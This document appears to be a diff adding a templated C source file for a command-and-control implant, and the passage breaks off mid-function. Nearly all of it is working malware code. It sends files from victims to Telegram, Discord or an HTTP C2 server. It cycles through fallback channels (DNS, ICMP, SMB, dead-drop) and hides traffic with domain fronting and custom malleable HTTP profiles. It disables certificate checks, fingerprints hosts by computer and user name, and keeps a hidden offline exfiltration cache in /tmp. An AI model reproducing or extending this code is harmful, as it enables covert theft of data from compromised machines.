@@ -1,0 +1,3019 @@
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+#include "hotpatch.h"
+{% if telegram_enabled %}
+#include "mod_telegram.h"
+{% endif %}
+{% if discord_enabled %}
+#include "mod_discord.h"
+{% endif %}
+{% if msf_tunnel_enabled %}
+#include "mod_msf_tunnel.h"
+{% endif %}
+{% if p2p_parent_host %}
+#include "mod_p2p.h"
+{% endif %}
+
+{% set has_tcp = "tcp" in config.transports %}
+{% set has_vtable = config.transports | reject("equalto", "tcp") | list | length > 0 %}
+{% set dual_transport = has_tcp and has_vtable %}
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#ifdef TELEGRAM_STANDALONE
+
+void c2_exfil(const char *tag, const char *data, int data_len) {
+    if (!data || data_len <= 0) return;
+    tg_exfil_hook(tag, (const unsigned char *)data, data_len);
+}
+
+void exfil_poll_cmd(void) {
+}
+
+void c2_exfil_file(const char *tag, const char *filepath) {
+    FILE *f = fopen(filepath, "rb");
+    if (!f) return;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (sz <= 0 || sz > 50 * 1024 * 1024) { fclose(f); return; }
+    char *buf = (char *)malloc(sz);
+    if (!buf) { fclose(f); return; }
+    fread(buf, 1, sz, f);
+    fclose(f);
+    c2_exfil(tag, buf, (int)sz);
+    free(buf);
+}
+
+unsigned char *seal_decrypt(const unsigned char *data, int data_len, int *out_len) {
+    (void)data; (void)data_len;
+    if (out_len) *out_len = 0;
+    return NULL;
+}
+
+int c2_rd_frame(const unsigned char *data, int data_sz,
+                char *input_buf, int input_buf_sz) {
+    (void)data; (void)data_sz;
+    (void)input_buf; (void)input_buf_sz;
+    return 0;
+}
+
+#elif defined(DISCORD_STANDALONE)
+
+void c2_exfil(const char *tag, const char *data, int data_len) {
+    if (!data || data_len <= 0) return;
+    dc_exfil_hook(tag, (const unsigned char *)data, data_len);
+}
+
+void exfil_poll_cmd(void) {
+
+}
+
+void c2_exfil_file(const char *tag, const char *filepath) {
+    FILE *f = fopen(filepath, "rb");
+    if (!f) return;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (sz <= 0 || sz > 25 * 1024 * 1024) { fclose(f); return; }  
+    char *buf = (char *)malloc(sz);
+    if (!buf) { fclose(f); return; }
+    fread(buf, 1, sz, f);
+    fclose(f);
+    c2_exfil(tag, buf, (int)sz);
+    free(buf);
+}
+
+unsigned char *seal_decrypt(const unsigned char *data, int data_len, int *out_len) {
+    (void)data; (void)data_len;
+    if (out_len) *out_len = 0;
+    return NULL;
+}
+
+int c2_rd_frame(const unsigned char *data, int data_sz,
+                char *input_buf, int input_buf_sz) {
+    (void)data; (void)data_sz;
+    (void)input_buf; (void)input_buf_sz;
+    return 0;
+}
+
+#else
+
+/* ══════════ Transport vtable + failover ══════════ */
+static const transport_t *_tr_list[TR_MAX];
+static int _tr_count = 0;
+static int _tr_active = 0;
+static int _tr_recheck = 0;
+#define TR_RECHECK_INTERVAL 30
+
+/* per-transport address config — primary saved at first failover, fallbacks baked in */
+typedef struct {
+    const char *host;
+    int port;
+    int http_port;
+    const char *dns_domain;
+    const char *dns_server;
+    const char *smb_host;
+    const char *smb_pipe;
+    const char *dd_url;
+    const char *dd_key;
+} _fb_cfg_t;
+
+static char _primary_host[256] = {0};
+static int  _primary_port      = 0;
+static int  _primary_http_port = 0;
+
+{% if config.fallback_transports %}
+static const _fb_cfg_t _fb_cfgs[] = {
+{% for fb in config.fallback_transports %}
+    {
+        "{{ fb.host or fb.smb_host or fb.dns_domain or '' }}",
+        {{ fb.port or 0 }},
+        {{ fb.http_port or 0 }},
+        "{{ fb.dns_domain or '' }}",
+        "{{ fb.dns_server or '' }}",
+        "{{ fb.smb_host or '' }}",
+        "{{ fb.smb_pipe or 'grvt' }}",
+        "{{ fb.dd_url or '' }}",
+        "{{ fb.dd_key or '' }}",
+    },
+{% endfor %}
+};
+static const int _fb_count = {{ config.fallback_transports | length }};
+{% endif %}
+
+void tr_register(const transport_t *t) {
+    if (_tr_count < TR_MAX)
+        _tr_list[_tr_count++] = t;
+}
+
+void tr_set_active(int idx) {
+    if (idx >= 0 && idx < _tr_count)
+        _tr_active = idx;
+}
+
+int tr_failover(void) {
+    if (_tr_count <= 1) return 0;
+    /* snapshot primary config on first call */
+    if (!_primary_host[0] && g_hp.c2_host[0])
+        strncpy(_primary_host, (const char *)g_hp.c2_host, sizeof(_primary_host) - 1);
+    if (!_primary_port)      _primary_port      = g_hp.c2_port;
+    if (!_primary_http_port) _primary_http_port = g_hp.http_port;
+
+    _tr_active = (_tr_active + 1) % _tr_count;
+
+    if (_tr_active == 0) {
+        /* cycled back to primary — restore original g_hp values */
+        strncpy((char *)g_hp.c2_host, _primary_host, sizeof(g_hp.c2_host) - 1);
+        g_hp.c2_port   = _primary_port;
+        g_hp.http_port = _primary_http_port;
+        return 1;
+    }
+
+{% if config.fallback_transports %}
+    int fb_idx = _tr_active - 1;
+    if (fb_idx >= 0 && fb_idx < _fb_count) {
+        const _fb_cfg_t *fb = &_fb_cfgs[fb_idx];
+        /* pick the most relevant host field for this transport type */
+        const char *new_host = fb->host[0]       ? fb->host       :
+                               fb->smb_host[0]   ? fb->smb_host   :
+                               fb->dns_domain[0] ? fb->dns_domain : NULL;
+        if (new_host) strncpy((char *)g_hp.c2_host, new_host, sizeof(g_hp.c2_host) - 1);
+        if (fb->port)      g_hp.c2_port   = fb->port;
+        if (fb->http_port) g_hp.http_port = fb->http_port;
+    }
+{% endif %}
+    return 1;
+}
+
+#ifdef DNS_TRANSPORT
+#include "transport_dns.h"
+#endif
+#ifdef WS_TRANSPORT
+#include "transport_ws.h"
+#endif
+#ifdef ICMP_TRANSPORT
+#include "transport_icmp.h"
+#endif
+#ifdef SMB_TRANSPORT
+#include "transport_smb.h"
+#endif
+#ifdef DEADDROP_TRANSPORT
+#include "transport_deaddrop.h"
+#endif
+#ifdef SAAS_TRANSPORT
+#include "transport_saas.h"
+#endif
+
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+/* ═════════════════ Offline exfil buffer ═════════════════ */
+#ifdef _WIN32
+#ifndef _WINDOWS_
+#include <windows.h>
+#endif
+#include <lmcons.h>
+static CRITICAL_SECTION _obuf_cs;
+static LONG             _obuf_cs_once = 0;
+static void _obuf_lock_init(void) {
+    if (InterlockedCompareExchange(&_obuf_cs_once, 1, 0) == 0)
+        InitializeCriticalSection(&_obuf_cs);
+}
+static void _obuf_lock(void)   { EnterCriticalSection(&_obuf_cs); }
+static void _obuf_unlock(void) { LeaveCriticalSection(&_obuf_cs); }
+#else
+#include <unistd.h>
+#include <pthread.h>
+static pthread_mutex_t _obuf_mtx = PTHREAD_MUTEX_INITIALIZER;
+static void _obuf_lock_init(void) {}
+static void _obuf_lock(void)   { pthread_mutex_lock(&_obuf_mtx); }
+static void _obuf_unlock(void) { pthread_mutex_unlock(&_obuf_mtx); }
+#endif
+
+#define OBUF_MAX_BYTES ({{ config.offline_buffer.max_mb | default(50) }}UL * 1024UL * 1024UL)
+
+static void _obuf_get_path(char *out, int sz) {
+#ifdef _WIN32
+{% if config.offline_buffer.path_windows %}
+    snprintf(out, sz, "{{ config.offline_buffer.path_windows }}");
+{% else %}
+    char tmp[MAX_PATH] = {0};
+    GetTempPathA(MAX_PATH, tmp);
+    char h[64] = {0}, u[64] = {0}; DWORD dsz;
+    dsz = (DWORD)sizeof(h); GetComputerNameA(h, &dsz);
+    dsz = (DWORD)sizeof(u); GetUserNameA(u, &dsz);
+    unsigned long long hv = 5381;
+    for (char *p = h; *p; p++) hv = ((hv << 5) + hv) + (unsigned char)*p;
+    for (char *p = u; *p; p++) hv = ((hv << 5) + hv) + (unsigned char)*p;
+    snprintf(out, sz, "%s%016llx.dat", tmp, hv);
+{% endif %}
+#else
+{% if config.offline_buffer.path_linux %}
+    snprintf(out, sz, "{{ config.offline_buffer.path_linux }}");
+{% else %}
+    char h[64] = {0}, u[64] = {0};
+    gethostname(h, sizeof(h) - 1);
+    const char *uu = getenv("USER");
+    if (!uu) uu = getenv("LOGNAME");
+    if (!uu) uu = "x";
+    strncpy(u, uu, sizeof(u) - 1);
+    unsigned long long hv = 5381;
+    for (char *p = h; *p; p++) hv = ((hv << 5) + hv) + (unsigned char)*p;
+    for (char *p = u; *p; p++) hv = ((hv << 5) + hv) + (unsigned char)*p;
+    snprintf(out, sz, "/tmp/.%016llx.dat", hv);
+{% endif %}
+#endif
+}
+
+static void _obuf_append(const char *tag, const char *data, int data_len) {
+    if (!tag || !data || data_len <= 0) return;
+    _obuf_lock_init();
+    _obuf_lock();
+    char path[512];
+    _obuf_get_path(path, sizeof(path));
+    long cur_sz = 0;
+    FILE *qf = fopen(path, "rb");
+    if (qf) { fseek(qf, 0, SEEK_END); cur_sz = (long)ftell(qf); fclose(qf); }
+    int tl = (int)strlen(tag);
+    if (cur_sz + 8 + tl + data_len > (long)OBUF_MAX_BYTES) { _obuf_unlock(); return; }
+    FILE *wf = fopen(path, "ab");
+    if (!wf) { _obuf_unlock(); return; }
+    fwrite(&tl,       4, 1, wf);
+    fwrite(&data_len, 4, 1, wf);
+    fwrite(tag,       1, (size_t)tl,       wf);
+    fwrite(data,      1, (size_t)data_len, wf);
+    fclose(wf);
+    _obuf_unlock();
+}
+
+typedef void (*_obuf_fn_t)(const char *tag, const char *data, int data_len);
+static volatile int _obuf_flushing = 0;
+
+static void _obuf_flush(_obuf_fn_t fn) {
+    if (_obuf_flushing) return;
+    _obuf_flushing = 1;
+    _obuf_lock_init();
+    _obuf_lock();
+    char path[512], tmp[516];
+    _obuf_get_path(path, sizeof(path));
+    snprintf(tmp, sizeof(tmp), "%s~", path);
+#ifdef _WIN32
+    if (!MoveFileExA(path, tmp, MOVEFILE_REPLACE_EXISTING)) { _obuf_unlock(); _obuf_flushing = 0; return; }
+#else
+    if (rename(path, tmp) != 0) { _obuf_unlock(); _obuf_flushing = 0; return; }
+#endif
+    _obuf_unlock();
+    FILE *f = fopen(tmp, "rb");
+    if (!f) { _obuf_flushing = 0; return; }
+    for (;;) {
+        int tl = 0, dl = 0;
+        if (fread(&tl, 4, 1, f) != 1) break;
+        if (fread(&dl, 4, 1, f) != 1) break;
+        if (tl <= 0 || tl > 128 || dl <= 0 || dl > 50 * 1024 * 1024) break;
+        char *ptag  = (char *)malloc((size_t)tl + 1); if (!ptag) break;
+        char *pdata = (char *)malloc((size_t)dl);      if (!pdata) { free(ptag); break; }
+        if ((int)fread(ptag,  1, (size_t)tl, f) != tl) { free(ptag); free(pdata); break; }
+        if ((int)fread(pdata, 1, (size_t)dl, f) != dl) { free(ptag); free(pdata); break; }
+        ptag[tl] = '\0';
+        fn(ptag, pdata, dl);
+        free(ptag); free(pdata);
+    }
+    fclose(f);
+#ifdef _WIN32
+    DeleteFileA(tmp);
+#else
+    unlink(tmp);
+#endif
+    _obuf_flushing = 0;
+}
+/* ════════════════════════════════════════════════════════ */
+{% endif %}
+
+#ifdef HTTP_TRANSPORT
+
+/* ── HTTP profile (per build) ─────────────────────────────────────────────── */
+{% set hp = config.http_profile | default({}, true) %}
+{% set hp_uris = hp.get('uris') or [] %}
+#define HT_URI_COUNT {{ hp_uris | length }}
+{% if hp_uris %}
+static const char *HT_URIS[HT_URI_COUNT] = {
+{% for u in hp_uris %}    "{{ u }}"{{ "," if not loop.last else "" }}
+{% endfor %}};
+static int ht_uri_i = 0;
+static const char *ht_uri(const char *dflt) {
+    if (HT_URI_COUNT <= 0) return dflt;
+    const char *u = HT_URIS[ht_uri_i % HT_URI_COUNT];
+    ht_uri_i++;
+    return u;
+}
+{% endif %}
+{% if hp.get('user_agent') %}
+#define HT_UA "{{ hp.get('user_agent') }}"
+{% endif %}
+{% if hp.get('cookie') %}
+#define HT_COOKIE "{{ hp.get('cookie') }}"
+{% endif %}
+{% if hp.get('headers') %}
+#define HT_PROFILE_EXTRA "{% for k, v in hp.get('headers').items() %}{{ k }}: {{ v }}\r\n{% endfor %}"
+{% endif %}
+{% if hp.get('body_encoding') == 'base64' %}
+#define HT_BODY_B64 1
+{% endif %}
+
+#if HT_URI_COUNT > 0
+static const char *_tr_pick_path(const char *path) {
+    if (path && strcmp(path, "/api/report") == 0) return ht_uri(path);
+    return path;
+}
+#endif
+
+
+/* Base64 for the profile body encoding. */
+static char *_tr_b64(const unsigned char *in, int n) {
+    static const char *T = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    int olen = 4 * ((n + 2) / 3);
+    char *out = (char *)malloc(olen + 1);
+    if (!out) return NULL;
+    int o = 0;
+    for (int i = 0; i < n; i += 3) {
+        unsigned int v = in[i] << 16;
+        if (i + 1 < n) v |= in[i+1] << 8;
+        if (i + 2 < n) v |= in[i+2];
+        out[o++] = T[(v >> 18) & 63];
+        out[o++] = T[(v >> 12) & 63];
+        out[o++] = (i + 1 < n) ? T[(v >> 6) & 63] : '=';
+        out[o++] = (i + 2 < n) ? T[v & 63] : '=';
+    }
+    out[o] = '\0';
+    return out;
+}
+
+
+
+#ifdef _WIN32
+#include <windows.h>
+#include <winhttp.h>
+#include "winhttp_dynamic.h"
+#include <lmcons.h>
+
+#define HT_HOST  "{{ config.c2_host }}"
+{% if config.c2_front_domain %}
+#define HT_CONNECT_HOST "{{ config.c2_front_domain }}"
+{% else %}
+#define HT_CONNECT_HOST HT_HOST
+{% endif %}
+#ifdef HT_PORT_OVERRIDE
+#define HT_PORT  HT_PORT_OVERRIDE
+#else
+#define HT_PORT  {{ config.http_port | default(8443) }}
+#endif
+#define HT_SSL   1
+#define HT_AUTH_TOKEN "{{ config.http_auth_token | default('') }}"
+
+
+
+{% set mp = config.malleable_profile | default('default') %}
+{% if mp and mp != 'default' %}
+#define HT_MALLEABLE     1
+#define HT_POLL_URI      "{{ config.malleable_poll_uri }}"
+#define HT_EXFIL_URI     "{{ config.malleable_exfil_uri }}"
+{% set poll_hdrs = config.malleable_poll_headers | default([]) %}
+{% set exfil_hdrs = config.malleable_exfil_headers | default([]) %}
+#define HT_POLL_EXTRA_HDRS  "{% for h in poll_hdrs %}{{ h[0] }}: {{ h[1] }}\r\n{% endfor %}"
+#define HT_EXFIL_EXTRA_HDRS "{% for h in exfil_hdrs %}{{ h[0] }}: {{ h[1] }}\r\n{% endfor %}"
+{% if config.malleable_exfil_transform == 'json_wrap' %}
+#define HT_EXFIL_JSON_WRAP  1
+#define HT_EXFIL_JSON_KEY   "{{ config.malleable_exfil_json_key }}"
+{% endif %}
+{% else %}
+#define HT_MALLEABLE     0
+{% endif %}
+
+static char g_ht_sid[17] = {0};
+static int  g_ht_ident   = 0;
+
+static void ht_init_sid(void) {
+    if (g_ht_sid[0]) return;
+    char h[64] = {0}, u[64] = {0};
+    DWORD sz;
+    sz = sizeof(h); GetComputerNameA(h, &sz);
+    sz = sizeof(u); GetUserNameA(u, &sz);
+    unsigned long long v = 5381;
+    for (char *p = h; *p; p++) v = ((v << 5) + v) + (unsigned char)*p;
+    for (char *p = u; *p; p++) v = ((v << 5) + v) + (unsigned char)*p;
+    v = ((v << 5) + v) + (unsigned long long)GetCurrentProcessId();
+    snprintf(g_ht_sid, 17, "%016llx", v);
+}
+
+static char *ht_request(const char *path, const char *narrow_hdrs,
+                         const void *body, int blen, int *resp_len) {
+    wchar_t whost[256], wpath[512];
+{% if config.c2_front_domain %}
+    MultiByteToWideChar(CP_ACP, 0, HT_CONNECT_HOST, -1, whost, 256);
+{% else %}
+    MultiByteToWideChar(CP_ACP, 0, (const char *)g_hp.c2_host, -1, whost, 256);
+{% endif %}
+    MultiByteToWideChar(CP_ACP, 0, path,    -1, wpath, 512);
+
+        char all_hdrs[1024];
+    all_hdrs[0] = '\0';
+#ifdef HT_COOKIE
+    snprintf(all_hdrs, sizeof(all_hdrs), "Cookie: %s\r\n", HT_COOKIE);
+#endif
+#ifdef HT_PROFILE_EXTRA
+    strncat(all_hdrs, HT_PROFILE_EXTRA, sizeof(all_hdrs) - strlen(all_hdrs) - 1);
+#endif
+    if (narrow_hdrs)
+        strncat(all_hdrs, narrow_hdrs, sizeof(all_hdrs) - strlen(all_hdrs) - 1);
+    const char *use_hdrs = all_hdrs[0] ? all_hdrs : NULL;
+
+#ifdef HT_UA
+    wchar_t wua[256];
+    MultiByteToWideChar(CP_ACP, 0, HT_UA, -1, wua, 256);
+#else
+    const wchar_t *wua = L"Mozilla/5.0 (Windows NT 10.0; Win64; x64)";
+#endif
+    HINTERNET hSess = WinHttpOpen(wua,
+        WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+        WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!hSess) return NULL;
+
+    HINTERNET hConn = WinHttpConnect(hSess, whost, (INTERNET_PORT)g_hp.http_port, 0);
+    if (!hConn) { WinHttpCloseHandle(hSess); return NULL; }
+
+    DWORD open_flags = HT_SSL ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET hReq = WinHttpOpenRequest(hConn,
+        (body && blen > 0) ? L"POST" : L"GET",
+        wpath, NULL, WINHTTP_NO_REFERER,
+        WINHTTP_DEFAULT_ACCEPT_TYPES, open_flags);
+    if (!hReq) {
+        WinHttpCloseHandle(hConn); WinHttpCloseHandle(hSess); return NULL;
+    }
+
+    if (HT_SSL) {
+        DWORD opt = SECURITY_FLAG_IGNORE_UNKNOWN_CA      |
+                    SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE |
+                    SECURITY_FLAG_IGNORE_CERT_CN_INVALID  |
+                    SECURITY_FLAG_IGNORE_CERT_DATE_INVALID;
+        WinHttpSetOption(hReq, WINHTTP_OPTION_SECURITY_FLAGS, &opt, sizeof(opt));
+    }
+
+{% if config.c2_front_domain %}
+    {
+        wchar_t wRealHost[256];
+        MultiByteToWideChar(CP_ACP, 0, (const char *)g_hp.c2_host, -1, wRealHost, 256);
+        wchar_t hostHdr[300];
+        _snwprintf(hostHdr, 300, L"Host: %s", wRealHost);
+        WinHttpAddRequestHeaders(hReq, hostHdr, (DWORD)-1L,
+            WINHTTP_ADDREQ_FLAG_ADD | WINHTTP_ADDREQ_FLAG_REPLACE);
+    }
+{% endif %}
+
+    BOOL ok;
+    if (body && blen > 0) {
+        char ctype[1400];
+        snprintf(ctype, sizeof(ctype), "Content-Type: application/octet-stream\r\n%s", use_hdrs ? use_hdrs : "");
+        wchar_t whdrs[1400];
+        MultiByteToWideChar(CP_ACP, 0, ctype, -1, whdrs, 1400);
+        ok = WinHttpSendRequest(hReq, whdrs, (DWORD)-1L,
+                                (LPVOID)body, (DWORD)blen, (DWORD)blen, 0);
+    } else {
+        wchar_t whdrs[1024];
+        if (use_hdrs)
+            MultiByteToWideChar(CP_ACP, 0, use_hdrs, -1, whdrs, 1024);
+        ok = WinHttpSendRequest(hReq,
+             use_hdrs ? whdrs : WINHTTP_NO_ADDITIONAL_HEADERS,
+             use_hdrs ? (DWORD)-1L : 0,
+             WINHTTP_NO_REQUEST_DATA, 0, 0, 0);
+    }
+
+    if (!ok || !WinHttpReceiveResponse(hReq, NULL)) {
+        WinHttpCloseHandle(hReq); WinHttpCloseHandle(hConn);
+        WinHttpCloseHandle(hSess); return NULL;
+    }
+
+    char *buf = NULL;
+    DWORD total = 0, avail = 0;
+    while (WinHttpQueryDataAvailable(hReq, &avail) && avail > 0) {
+        char *tmp = (char *)realloc(buf, total + avail + 1);
+        if (!tmp) break;
+        buf = tmp;
+        DWORD nread = 0;
+        WinHttpReadData(hReq, buf + total, avail, &nread);
+        total += nread;
+        buf[total] = '\0';
+    }
+    WinHttpCloseHandle(hReq);
+    WinHttpCloseHandle(hConn);
+    WinHttpCloseHandle(hSess);
+    if (resp_len) *resp_len = (int)total;
+    return buf;
+}
+
+static const transport_t _tr_http = { "http", ht_request };
+
+static void _tr_register_all(void) {
+    if (_tr_count > 0) return;
+{% for tr in config.transports %}
+{% if tr == "http" %}
+    tr_register(&_tr_http);
+{% elif tr == "dns" %}
+#ifdef DNS_TRANSPORT
+    tr_register(&tr_dns);
+#endif
+{% elif tr == "ws" %}
+#ifdef WS_TRANSPORT
+    tr_register(&tr_ws);
+#endif
+{% elif tr == "icmp" %}
+#ifdef ICMP_TRANSPORT
+    tr_register(&tr_icmp);
+#endif
+{% elif tr == "smb" %}
+#ifdef SMB_TRANSPORT
+    tr_register(&tr_smb);
+#endif
+{% elif tr == "deaddrop" %}
+#ifdef DEADDROP_TRANSPORT
+    tr_register(&tr_deaddrop);
+#endif
+{% elif tr == "saas" %}
+#ifdef SAAS_TRANSPORT
+    tr_register(&tr_saas);
+#endif
+{% endif %}
+{% endfor %}
+    if (_tr_count == 0) tr_register(&_tr_http);
+}
+
+static char *_tr_request(const char *path, const char *hdrs,
+                          const void *body, int body_len, int *resp_len) {
+#ifdef HT_BODY_B64
+    char *_b64 = NULL, *_hdrs2 = NULL;
+    if (body && body_len > 0) {
+        _b64 = _tr_b64((const unsigned char *)body, body_len);
+        if (_b64) {
+            size_t hl = strlen(hdrs ? hdrs : "");
+            _hdrs2 = (char *)malloc(hl + 32);
+            if (_hdrs2) {
+                snprintf(_hdrs2, hl + 32, "%sX-Enc: b64\r\n", hdrs ? hdrs : "");
+                hdrs = _hdrs2;
+            }
+            body = _b64;
+            body_len = (int)strlen(_b64);
+        }
+    }
+#endif
+#if HT_URI_COUNT > 0
+    path = _tr_pick_path(path);
+#endif
+    _tr_register_all();
+    char *r = _tr_list[_tr_active]->request(path, hdrs, body, body_len, resp_len);
+    if (r) {
+        _tr_recheck = 0;
+#ifdef HT_BODY_B64
+        free(_b64); free(_hdrs2);
+#endif
+        return r;
+    }
+    if (_tr_count <= 1) return NULL;
+    int orig = _tr_active;
+    for (int i = 1; i < _tr_count; i++) {
+        _tr_active = (orig + i) % _tr_count;
+        r = _tr_list[_tr_active]->request(path, hdrs, body, body_len, resp_len);
+        if (r) return r;
+    }
+    _tr_active = orig;
+#ifdef HT_BODY_B64
+    free(_b64); free(_hdrs2);
+#endif
+    return NULL;
+}
+
+static void ht_send_ident(void) {
+    char h[64] = {0}, u[64] = {0};
+    DWORD sz;
+    sz = sizeof(h); GetComputerNameA(h, &sz);
+    sz = sizeof(u); GetUserNameA(u, &sz);
+    char body[200];
+    int blen = snprintf(body, sizeof(body), "%s\n%s\nwindows", h, u);
+    char hdrs[512];
+    snprintf(hdrs, sizeof(hdrs),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: IDENT\r\nX-Grevikt-Build: %s\r\n"
+#if HT_MALLEABLE
+        HT_EXFIL_EXTRA_HDRS
+#endif
+        , g_ht_sid, HT_AUTH_TOKEN);
+#if HT_MALLEABLE
+    char *r = _tr_request(HT_EXFIL_URI, hdrs, body, blen, NULL);
+#else
+    char *r = _tr_request("/api/report", hdrs, body, blen, NULL);
+#endif
+    if (r) { free(r); g_ht_ident = 1; }
+}
+
+{% if config.saas_pubkey_win is defined %}
+/* ── SaaS seal (asymmetric crypto lock-in) ── */
+
+static const unsigned char _seal_pk[] = { {{ config.saas_pubkey_win }} };
+#define SEAL_PK_LEN {{ config.saas_pubkey_win_len }}
+
+typedef long SEAL_NT;
+#define SEAL_OK(s) ((SEAL_NT)(s) >= 0)
+
+typedef SEAL_NT (WINAPI *fn_bc_open)(void**, const wchar_t*, const wchar_t*, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_ikp)(void*, void*, const wchar_t*, void**, unsigned char*, DWORD, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_enc)(void*, unsigned char*, DWORD, void*, unsigned char*, DWORD, unsigned char*, DWORD, DWORD*, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_dec)(void*, unsigned char*, DWORD, void*, unsigned char*, DWORD, unsigned char*, DWORD, DWORD*, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_gsk)(void*, void**, unsigned char*, DWORD, unsigned char*, DWORD, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_sp)(void*, const wchar_t*, unsigned char*, DWORD, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_gr)(void*, unsigned char*, DWORD, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_dk)(void*);
+typedef SEAL_NT (WINAPI *fn_bc_ch)(void*, void**, unsigned char*, DWORD, unsigned char*, DWORD, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_hd)(void*, unsigned char*, DWORD, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_fh)(void*, unsigned char*, DWORD, DWORD);
+typedef SEAL_NT (WINAPI *fn_bc_dh)(void*);
+
+static struct {
+    fn_bc_open Open; fn_bc_ikp ImportKey; fn_bc_enc Enc; fn_bc_dec Dec;
+    fn_bc_gsk GenSym; fn_bc_sp SetProp; fn_bc_gr GenRand;
+    fn_bc_dk DelKey; fn_bc_ch CrHash; fn_bc_hd HData;
+    fn_bc_fh FinHash; fn_bc_dh DelHash;
+    void *hRsa, *hRsaKey, *hAes, *hHmac;
+    unsigned char sk[32];
+    int loaded, done;
+} _sl;
+
+static int seal_load(void) {
+    if (_sl.loaded) return 1;
+    HMODULE h = LoadLibraryA("bcrypt.dll");
+    if (!h) return 0;
+    _sl.Open      = (fn_bc_open)GetProcAddress(h, "BCryptOpenAlgorithmProvider");
+    _sl.ImportKey  = (fn_bc_ikp)GetProcAddress(h, "BCryptImportKeyPair");
+    _sl.Enc        = (fn_bc_enc)GetProcAddress(h, "BCryptEncrypt");
+    _sl.Dec        = (fn_bc_dec)GetProcAddress(h, "BCryptDecrypt");
+    _sl.GenSym     = (fn_bc_gsk)GetProcAddress(h, "BCryptGenerateSymmetricKey");
+    _sl.SetProp    = (fn_bc_sp)GetProcAddress(h, "BCryptSetProperty");
+    _sl.GenRand    = (fn_bc_gr)GetProcAddress(h, "BCryptGenRandom");
+    _sl.DelKey     = (fn_bc_dk)GetProcAddress(h, "BCryptDestroyKey");
+    _sl.CrHash     = (fn_bc_ch)GetProcAddress(h, "BCryptCreateHash");
+    _sl.HData      = (fn_bc_hd)GetProcAddress(h, "BCryptHashData");
+    _sl.FinHash    = (fn_bc_fh)GetProcAddress(h, "BCryptFinishHash");
+    _sl.DelHash    = (fn_bc_dh)GetProcAddress(h, "BCryptDestroyHash");
+    if (!_sl.Open || !_sl.ImportKey || !_sl.Enc || !_sl.GenSym ||
+        !_sl.GenRand || !_sl.CrHash || !_sl.HData || !_sl.FinHash ||
+        !_sl.DelHash) return 0;
+    if (!SEAL_OK(_sl.Open(&_sl.hRsa, L"RSA", NULL, 0))) return 0;
+    if (!SEAL_OK(_sl.ImportKey(_sl.hRsa, NULL, L"RSAPUBLICBLOB",
+            &_sl.hRsaKey, (unsigned char *)_seal_pk, SEAL_PK_LEN, 0))) return 0;
+    if (!SEAL_OK(_sl.Open(&_sl.hAes, L"AES", NULL, 0))) return 0;
+    if (_sl.SetProp)
+        _sl.SetProp(_sl.hAes, L"ChainingMode", (unsigned char *)L"ChainingModeCBC", 34, 0);
+    if (!SEAL_OK(_sl.Open(&_sl.hHmac, L"SHA256", NULL, 8))) return 0;
+    _sl.GenRand(NULL, _sl.sk, 32, 2);
+    _sl.loaded = 1;
+    return 1;
+}
+
+static int seal_exchange(void) {
+    if (_sl.done) return 1;
+    if (!_sl.loaded && !seal_load()) return 0;
+    unsigned char enc[256];
+    DWORD enc_len = sizeof(enc);
+    struct { const wchar_t *alg; unsigned char *lbl; DWORD lbl_len; } oaep = { L"SHA256", NULL, 0 };
+    if (!SEAL_OK(_sl.Enc(_sl.hRsaKey, _sl.sk, 32, &oaep,
+            NULL, 0, enc, sizeof(enc), &enc_len, 4))) return 0;
+    char hdrs[256];
+    snprintf(hdrs, sizeof(hdrs),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: SEAL\r\nX-Grevikt-Build: %s\r\n",
+        g_ht_sid, HT_AUTH_TOKEN);
+    char *r = _tr_request("/api/report", hdrs, enc, (int)enc_len, NULL);
+    if (!r) return 0;
+    free(r);
+    _sl.done = 1;
+    return 1;
+}
+
+static unsigned char *seal_enc(const unsigned char *data, int len, int *out_len) {
+    if (!_sl.loaded) { *out_len = 0; return NULL; }
+    unsigned char iv[16];
+    _sl.GenRand(NULL, iv, 16, 2);
+    void *hk = NULL;
+    if (!SEAL_OK(_sl.GenSym(_sl.hAes, &hk, NULL, 0, _sl.sk, 32, 0)))
+        { *out_len = 0; return NULL; }
+    DWORD ct_sz = 0;
+    unsigned char iv2[16];
+    memcpy(iv2, iv, 16);
+    _sl.Enc(hk, (unsigned char *)data, len, NULL, iv2, 16, NULL, 0, &ct_sz, 1);
+    unsigned char *buf = (unsigned char *)malloc(16 + ct_sz);
+    if (!buf) { _sl.DelKey(hk); *out_len = 0; return NULL; }
+    memcpy(buf, iv, 16);
+    DWORD actual = 0;
+    memcpy(iv2, iv, 16);
+    SEAL_NT st = _sl.Enc(hk, (unsigned char *)data, len, NULL,
+        iv2, 16, buf + 16, ct_sz, &actual, 1);
+    _sl.DelKey(hk);
+    if (!SEAL_OK(st)) { free(buf); *out_len = 0; return NULL; }
+    *out_len = 16 + (int)actual;
+    return buf;
+}
+
+static int seal_verify_cmd(const char *resp) {
+    int rlen = (int)strlen(resp);
+    if (rlen < 65 || resp[64] != ':') return 0;
+    unsigned char got[32], exp[32];
+    for (int i = 0; i < 32; i++) {
+        unsigned int b;
+        char hx[3] = { resp[i*2], resp[i*2+1], 0 };
+        if (sscanf(hx, "%02x", &b) != 1) return 0;
+        got[i] = (unsigned char)b;
+    }
+    void *hh = NULL;
